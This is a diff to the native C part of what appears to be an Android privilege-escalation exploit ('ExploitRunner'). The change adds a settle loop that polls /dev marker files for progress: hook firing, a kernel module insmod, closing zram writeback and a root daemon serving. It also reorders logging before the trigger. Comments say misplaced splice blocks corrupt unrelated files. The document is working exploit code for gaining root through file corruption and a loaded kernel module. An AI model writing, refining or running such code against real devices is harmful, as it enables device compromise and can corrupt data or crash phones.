@@ -712,12 +712,12 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
 
     REPORTLN("@phase native_stray_check");
     rc = 2;
-    usleep(500000);
     /* o1s stray filter: round-0 mismatches mean splice blocks
      * landed wrong (somewhere!); retries fix the TARGET files but the
      * stray victims stay corrupt (zram BUG_ON #133-139 proven pattern).
      * Abort disasters (>150 first-try bad blocks); the rest proceed at
      * residual risk. This gate, not retries, decides trigger-worthiness.
+     * Report it BEFORE settling: HZH4 0.3.4 rebooted inside this window.
      */
     REPORTLN("stray meter: %d round-0 bad blocks", g_round0_bad);
     if (g_round0_bad > 150) {
@@ -725,8 +725,36 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
         rc = 3;
         goto done;
     }
-    REPORTLN("@phase native_df_self_insmod");
+    REPORTLN("@phase native_settle_hook");
+    int early_df = 0, early_hook = 0, early_r0 = 0;
+    int early_r1 = 0, early_wb = 0, early_daemon = 0;
+    for (int settle = 0; settle < 50; settle++) {
+        usleep(10000);
+        if (!early_df && has_marker("/dev/df")) {
+            early_df = 1; REPORTLN("early marker: libc++ mutex acquired");
+        }
+        if (!early_hook && has_marker("/dev/dfH")) {
+            early_hook = 1; REPORTLN("early marker: hook fired before explicit trigger");
+        }
+        if (!early_r0 && has_marker("/dev/dfr0")) {
+            early_r0 = 1; REPORTLN("early marker: df_self insmod exit 0");
+        }
+        if (!early_r1 && has_marker("/dev/dfr1")) {
+            early_r1 = 1; REPORTLN("early marker: df_self insmod NONZERO");
+        }
+        if (!early_wb && has_marker("/dev/dfWB")) {
+            early_wb = 1; REPORTLN("early marker: df_self closed zram writeback");
+        }
+        if (!early_daemon && has_marker("/dev/dfm0")) {
+            early_daemon = 1; REPORTLN("early marker: root daemon serving");
+        }
+    }
+    REPORTLN("settle markers: df=%d hook=%d r0=%d r1=%d wb=%d daemon=%d",
+             early_df, early_hook, early_r0, early_r1, early_wb, early_daemon);
+    /* Log before the checkpoint: reporting that exact phase releases the
+     * Java property traffic and may fire the armed hook immediately. */
     REPORTLN("* triggering...");
+    REPORTLN("@phase native_df_self_insmod");
     createOrphanProcess(reporter);
 
     static const struct {
